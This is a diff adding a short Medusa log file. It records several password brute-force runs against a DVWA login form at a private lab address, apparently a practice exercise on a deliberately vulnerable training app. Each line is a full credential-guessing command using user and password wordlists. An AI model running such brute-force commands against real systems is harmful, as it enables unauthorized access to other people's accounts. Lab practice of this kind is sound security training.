@@ -1,0 +1,14 @@
+# Medusa v.2.3 (2026-12-12 20:53:54)
+# medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M http-form -m FORM:/dvwa/login.php:post:username=&password=&Login=Login:Login failed -t 2 -O logs/dvwa_http.log 
+# Medusa v.2.3 (2026-12-12 20:54:49)
+# medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/login.php:post:username=&password=&Login=Login -m DENY:Login failed -t 2 -O logs/dvwa_http.log 
+# Medusa has finished (2026-12-12 20:54:49).
+# Medusa v.2.3 (2026-12-12 20:59:51)
+# medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/login.php:post:username=&password=&Login=Login:Login failed -t 2 -O logs/dvwa_http.log 
+# Medusa has finished (2026-12-12 20:59:51).
+# Medusa v.2.3 (2026-12-12 21:02:55)
+# medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/login.php:post:username=&password=&Login=Login:Login failed -t 2 -O logs/dvwa_http.log 
+# Medusa has finished (2026-12-12 21:02:55).
+# Medusa v.2.3 (2026-12-12 21:12:02)
+# medusa -h 192.168.56.102 -U wordlists/users.txt -P wordlists/passwords.txt -M web-form -m FORM:/dvwa/login.php:post:username=&password=&Login=Login -m DENY:Login failed -t 2 -O logs/dvwa_http.log 
+# Medusa has finished (2026-12-12 21:12:02).
